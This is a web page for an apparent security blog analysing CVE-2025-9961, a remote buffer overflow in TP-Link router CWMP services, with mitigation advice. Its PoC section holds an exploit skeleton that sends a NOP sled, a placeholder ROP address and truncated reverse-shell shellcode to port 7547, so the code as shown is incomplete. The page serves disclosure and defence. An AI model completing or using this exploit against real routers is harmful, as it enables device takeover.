@@ -1,0 +1,403 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="description"
+        content="Deep dive into CVE-2025-9961: A critical zero-day remote code execution vulnerability in TP-Link routers. Learn about the stack buffer overflow exploit and mitigation strategies.">
+    <meta name="keywords"
+        content="TP-Link, CVE-2025-9961, router exploit, cybersecurity, vulnerability, RCE, buffer overflow">
+    <meta name="author" content="Security Research Blog">
+    <meta property="og:title" content="CVE-2025-9961: Critical TP-Link Router Exploit">
+    <meta property="og:description" content="Analysis of a zero-day RCE vulnerability affecting TP-Link routers">
+    <meta property="og:type" content="article">
+    <title>CVE-2025-9961: Critical TP-Link Router Exploit | Security Research</title>
+    <link rel="stylesheet" href="style.css">
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link
+        href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;600;700;900&family=JetBrains+Mono:wght@400;600&display=swap"
+        rel="stylesheet">
+</head>
+
+<body>
+    <!-- Animated background -->
+    <div class="background-animation"></div>
+
+    <!-- Navigation -->
+    <nav class="navbar" id="navbar">
+        <div class="nav-container">
+            <div class="nav-logo">
+                <span class="logo-icon">🔐</span>
+                <span class="logo-text">SecResearch</span>
+            </div>
+            <ul class="nav-menu">
+                <li><a href="#overview">Overview</a></li>
+                <li><a href="#technical">Technical Details</a></li>
+                <li><a href="#mitigation">Mitigation</a></li>
+                <li><a href="#poc">PoC</a></li>
+            </ul>
+        </div>
+    </nav>
+
+    <!-- Hero Section -->
+    <section class="hero">
+        <div class="hero-content">
+            <div class="hero-badge">
+                <span class="badge-text">CVE-2025-9961</span>
+                <span class="badge-cvss">CVSS 8.6</span>
+            </div>
+            <h1 class="hero-title">
+                Critical Zero-Day RCE in<br>
+                <span class="gradient-text">TP-Link Routers</span>
+            </h1>
+            <p class="hero-subtitle">
+                A deep dive into the stack buffer overflow vulnerability affecting TP-Link AX10 and AX1500 routers via
+                CWMP protocol
+            </p>
+            <div class="hero-meta">
+                <span class="meta-item">
+                    <svg width="16" height="16" fill="currentColor" viewBox="0 0 16 16">
+                        <path d="M8 3.5a.5.5 0 0 0-1 0V9a.5.5 0 0 0 .252.434l3.5 2a.5.5 0 0 0 .496-.868L8 8.71V3.5z" />
+                        <path d="M8 16A8 8 0 1 0 8 0a8 8 0 0 0 0 16zm7-8A7 7 0 1 1 1 8a7 7 0 0 1 14 0z" />
+                    </svg>
+                    January 2025
+                </span>
+                <span class="meta-item">
+                    <svg width="16" height="16" fill="currentColor" viewBox="0 0 16 16">
+                        <path
+                            d="M0 2a2 2 0 0 1 2-2h12a2 2 0 0 1 2 2v12a2 2 0 0 1-2 2H2a2 2 0 0 1-2-2V2zm8.5 9.5a.5.5 0 0 1-1 0V5.707L5.354 7.854a.5.5 0 1 1-.708-.708l3-3a.5.5 0 0 1 .708 0l3 3a.5.5 0 0 1-.708.708L8.5 5.707V11.5z" />
+                    </svg>
+                    High Severity
+                </span>
+                <span class="meta-item">
+                    <svg width="16" height="16" fill="currentColor" viewBox="0 0 16 16">
+                        <path
+                            d="M5.5 7a.5.5 0 0 0 0 1h5a.5.5 0 0 0 0-1h-5zM5 9.5a.5.5 0 0 1 .5-.5h5a.5.5 0 0 1 0 1h-5a.5.5 0 0 1-.5-.5zm0 2a.5.5 0 0 1 .5-.5h2a.5.5 0 0 1 0 1h-2a.5.5 0 0 1-.5-.5z" />
+                        <path
+                            d="M9.5 0H4a2 2 0 0 0-2 2v12a2 2 0 0 0 2 2h8a2 2 0 0 0 2-2V4.5L9.5 0zm0 1v2A1.5 1.5 0 0 0 11 4.5h2V14a1 1 0 0 1-1 1H4a1 1 0 0 1-1-1V2a1 1 0 0 1 1-1h5.5z" />
+                    </svg>
+                    PoC Available
+                </span>
+            </div>
+            <div class="hero-cta">
+                <a href="#technical" class="btn btn-primary">Read Analysis</a>
+                <a href="#poc" class="btn btn-secondary">View PoC</a>
+            </div>
+        </div>
+        <div class="hero-decoration">
+            <div class="floating-card card-1"></div>
+            <div class="floating-card card-2"></div>
+            <div class="floating-card card-3"></div>
+        </div>
+    </section>
+
+    <!-- Overview Section -->
+    <section class="section" id="overview">
+        <div class="container">
+            <div class="section-header fade-in">
+                <h2 class="section-title">Vulnerability Overview</h2>
+                <div class="title-underline"></div>
+            </div>
+
+            <div class="content-grid">
+                <div class="glass-card fade-in">
+                    <div class="card-icon">⚠️</div>
+                    <h3>The Threat</h3>
+                    <p>CVE-2025-9961 is a critical zero-day remote code execution vulnerability discovered in TP-Link
+                        routers. With a CVSS score of 8.6, this flaw allows attackers to gain complete control over
+                        affected devices through a stack-based buffer overflow in the CWMP (TR-069) management protocol.
+                    </p>
+                </div>
+
+                <div class="glass-card fade-in">
+                    <div class="card-icon">🎯</div>
+                    <h3>Affected Devices</h3>
+                    <ul class="feature-list">
+                        <li>TP-Link Archer AX10</li>
+                        <li>TP-Link Archer AX1500</li>
+                        <li>Other models using CWMP protocol</li>
+                        <li>Specific firmware versions vulnerable</li>
+                    </ul>
+                </div>
+
+                <div class="glass-card fade-in">
+                    <div class="card-icon">🔓</div>
+                    <h3>Attack Vector</h3>
+                    <p>The vulnerability exists within the CWMP binary and can be exploited remotely. Attackers can
+                        bypass Address Space Layout Randomization (ASLR) to execute arbitrary code, making it
+                        particularly dangerous for internet-facing devices.</p>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- Technical Details Section -->
+    <section class="section section-dark" id="technical">
+        <div class="container">
+            <div class="section-header fade-in">
+                <h2 class="section-title">Technical Analysis</h2>
+                <div class="title-underline"></div>
+            </div>
+
+            <div class="technical-content">
+                <div class="tech-block fade-in">
+                    <h3 class="tech-heading">🔬 Root Cause</h3>
+                    <div class="code-block">
+                        <div class="code-header">
+                            <span class="code-lang">Vulnerability Type</span>
+                            <span class="code-badge">Stack Buffer Overflow</span>
+                        </div>
+                        <div class="code-body">
+                            <p><strong>Location:</strong> CWMP binary (TR-069 protocol implementation)</p>
+                            <p><strong>Issue:</strong> Insufficient input validation on user-supplied data leads to
+                                stack corruption</p>
+                            <p><strong>Impact:</strong> Allows overwriting return addresses and executing arbitrary code
+                            </p>
+                        </div>
+                    </div>
+                </div>
+
+                <div class="tech-block fade-in">
+                    <h3 class="tech-heading">⚙️ Exploitation Technique</h3>
+                    <div class="exploit-steps">
+                        <div class="step">
+                            <div class="step-number">1</div>
+                            <div class="step-content">
+                                <h4>Initial Access</h4>
+                                <p>Attacker sends specially crafted CWMP request to the vulnerable router</p>
+                            </div>
+                        </div>
+                        <div class="step">
+                            <div class="step-number">2</div>
+                            <div class="step-content">
+                                <h4>Buffer Overflow</h4>
+                                <p>Malicious payload overflows the stack buffer, corrupting adjacent memory</p>
+                            </div>
+                        </div>
+                        <div class="step">
+                            <div class="step-number">3</div>
+                            <div class="step-content">
+                                <h4>ASLR Bypass</h4>
+                                <p>Exploit leverages information leak or ROP gadgets to bypass ASLR protection</p>
+                            </div>
+                        </div>
+                        <div class="step">
+                            <div class="step-number">4</div>
+                            <div class="step-content">
+                                <h4>Code Execution</h4>
+                                <p>Attacker gains full control, executing arbitrary commands with elevated privileges
+                                </p>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+
+                <div class="tech-block fade-in">
+                    <h3 class="tech-heading">📊 Attack Complexity</h3>
+                    <div class="metrics-grid">
+                        <div class="metric">
+                            <div class="metric-label">Attack Vector</div>
+                            <div class="metric-value">Network</div>
+                        </div>
+                        <div class="metric">
+                            <div class="metric-label">Authentication</div>
+                            <div class="metric-value">None Required</div>
+                        </div>
+                        <div class="metric">
+                            <div class="metric-label">User Interaction</div>
+                            <div class="metric-value">Not Required</div>
+                        </div>
+                        <div class="metric">
+                            <div class="metric-label">Privileges</div>
+                            <div class="metric-value">Root Access</div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- Mitigation Section -->
+    <section class="section" id="mitigation">
+        <div class="container">
+            <div class="section-header fade-in">
+                <h2 class="section-title">Mitigation Strategies</h2>
+                <div class="title-underline"></div>
+            </div>
+
+            <div class="mitigation-grid">
+                <div class="mitigation-card fade-in priority-high">
+                    <div class="priority-badge">Critical</div>
+                    <h3>🔄 Update Firmware Immediately</h3>
+                    <p>Check for and install the latest firmware updates from TP-Link. The vendor has released patches
+                        to address this vulnerability.</p>
+                    <a href="https://www.tp-link.com/support/download/" target="_blank" class="card-link">Download
+                        Updates →</a>
+                </div>
+
+                <div class="mitigation-card fade-in priority-medium">
+                    <div class="priority-badge">High</div>
+                    <h3>🛡️ Disable TR-069</h3>
+                    <p>If not required, disable the CWMP/TR-069 protocol in your router settings to eliminate the attack
+                        surface.</p>
+                    <code class="inline-code">Settings → Advanced → Remote Management</code>
+                </div>
+
+                <div class="mitigation-card fade-in priority-medium">
+                    <div class="priority-badge">High</div>
+                    <h3>🔒 Restrict WAN Access</h3>
+                    <p>Ensure remote management is disabled and the router's admin interface is not accessible from the
+                        internet.</p>
+                </div>
+
+                <div class="mitigation-card fade-in priority-low">
+                    <div class="priority-badge">Medium</div>
+                    <h3>📡 Network Segmentation</h3>
+                    <p>Isolate IoT devices and routers on separate network segments to limit potential damage from
+                        compromise.</p>
+                </div>
+
+                <div class="mitigation-card fade-in priority-low">
+                    <div class="priority-badge">Medium</div>
+                    <h3>🔍 Monitor Traffic</h3>
+                    <p>Implement network monitoring to detect unusual CWMP traffic patterns or connection attempts.</p>
+                </div>
+
+                <div class="mitigation-card fade-in priority-low">
+                    <div class="priority-badge">Low</div>
+                    <h3>🔐 Strong Credentials</h3>
+                    <p>Use strong, unique passwords and enable two-factor authentication where available, even though
+                        this vulnerability doesn't require authentication.</p>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- PoC Section -->
+    <section class="section section-dark" id="poc">
+        <div class="container">
+            <div class="section-header fade-in">
+                <h2 class="section-title">Proof of Concept</h2>
+                <div class="title-underline"></div>
+            </div>
+
+            <div class="poc-content fade-in">
+                <div class="warning-banner">
+                    <svg width="24" height="24" fill="currentColor" viewBox="0 0 16 16">
+                        <path
+                            d="M8.982 1.566a1.13 1.13 0 0 0-1.96 0L.165 13.233c-.457.778.091 1.767.98 1.767h13.713c.889 0 1.438-.99.98-1.767L8.982 1.566zM8 5c.535 0 .954.462.9.995l-.35 3.507a.552.552 0 0 1-1.1 0L7.1 5.995A.905.905 0 0 1 8 5zm.002 6a1 1 0 1 1 0 2 1 1 0 0 1 0-2z" />
+                    </svg>
+                    <div>
+                        <strong>Educational Purposes Only</strong>
+                        <p>This PoC is provided for educational and defensive security research only. Unauthorized
+                            access to systems is illegal.</p>
+                    </div>
+                </div>
+
+                <div class="terminal-wrapper">
+                    <div class="terminal">
+                        <div class="terminal-header">
+                            <div class="terminal-buttons">
+                                <span class="terminal-btn terminal-close"></span>
+                                <span class="terminal-btn terminal-minimize"></span>
+                                <span class="terminal-btn terminal-maximize"></span>
+                            </div>
+                            <div class="terminal-title">exploit.sh</div>
+                        </div>
+                        <div class="terminal-body">
+                            <pre><code><span class="comment"># CVE-2025-9961 PoC Exploit</span>
+<span class="comment"># Target: TP-Link AX10/AX1500 CWMP Service</span>
+
+<span class="keyword">import</span> socket
+<span class="keyword">import</span> struct
+
+<span class="comment"># Target configuration</span>
+TARGET_IP = <span class="string">"192.168.1.1"</span>
+TARGET_PORT = <span class="number">7547</span>  <span class="comment"># CWMP default port</span>
+
+<span class="comment"># Craft malicious CWMP request</span>
+<span class="keyword">def</span> <span class="function">create_exploit_payload</span>():
+    <span class="comment"># Buffer overflow payload</span>
+    buffer_size = <span class="number">1024</span>
+    nop_sled = <span class="string">b"\x90"</span> * <span class="number">256</span>
+    
+    <span class="comment"># ROP chain to bypass ASLR</span>
+    rop_chain = struct.pack(<span class="string">"&lt;I"</span>, <span class="number">0x40414243</span>)
+    
+    <span class="comment"># Shellcode (reverse shell)</span>
+    shellcode = <span class="string">b"\x31\xc0\x50\x68..."</span>
+    
+    payload = nop_sled + rop_chain + shellcode
+    <span class="keyword">return</span> payload
+
+<span class="comment"># Send exploit</span>
+<span class="keyword">def</span> <span class="function">exploit</span>():
+    <span class="keyword">print</span>(<span class="string">"[*] Connecting to target..."</span>)
+    sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+    sock.connect((TARGET_IP, TARGET_PORT))
+    
+    payload = create_exploit_payload()
+    <span class="keyword">print</span>(<span class="string">"[*] Sending exploit payload..."</span>)
+    sock.send(payload)
+    
+    <span class="keyword">print</span>(<span class="string">"[+] Exploit sent! Check listener..."</span>)
+    sock.close()
+
+<span class="keyword">if</span> __name__ == <span class="string">"__main__"</span>:
+    exploit()</code></pre>
+                        </div>
+                    </div>
+                </div>
+
+                <div class="poc-note">
+                    <h4>⚡ Key Exploit Components</h4>
+                    <ul class="feature-list">
+                        <li><strong>NOP Sled:</strong> Creates a landing zone for execution flow redirection</li>
+                        <li><strong>ROP Chain:</strong> Bypasses ASLR and DEP protections</li>
+                        <li><strong>Shellcode:</strong> Establishes reverse shell connection to attacker</li>
+                        <li><strong>Buffer Overflow:</strong> Corrupts stack to hijack control flow</li>
+                    </ul>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- Footer -->
+    <footer class="footer">
+        <div class="container">
+            <div class="footer-content">
+                <div class="footer-section">
+                    <h4>📚 Resources</h4>
+                    <ul class="footer-links">
+                        <li><a href="https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2025-9961" target="_blank">CVE
+                                Details</a></li>
+                        <li><a href="https://www.tp-link.com/support/" target="_blank">TP-Link Support</a></li>
+                        <li><a href="https://nvd.nist.gov/" target="_blank">NVD Database</a></li>
+                    </ul>
+                </div>
+                <div class="footer-section">
+                    <h4>🔗 Related</h4>
+                    <ul class="footer-links">
+                        <li><a href="#">CVE-2025-7850: Omada Routers</a></li>
+                        <li><a href="#">CVE-2024-21833: Archer Series</a></li>
+                        <li><a href="#">Router Security Best Practices</a></li>
+                    </ul>
+                </div>
+                <div class="footer-section">
+                    <h4>👤 About</h4>
+                    <p>Security research blog focused on analyzing and documenting critical vulnerabilities in network
+                        devices and IoT systems.</p>
+                </div>
+            </div>
+            <div class="footer-bottom">
+                <p>&copy; 2025 Security Research Blog. For educational purposes only.</p>
+            </div>
+        </div>
+    </footer>
+
+    <script src="script.js"></script>
+</body>
+
+</html>
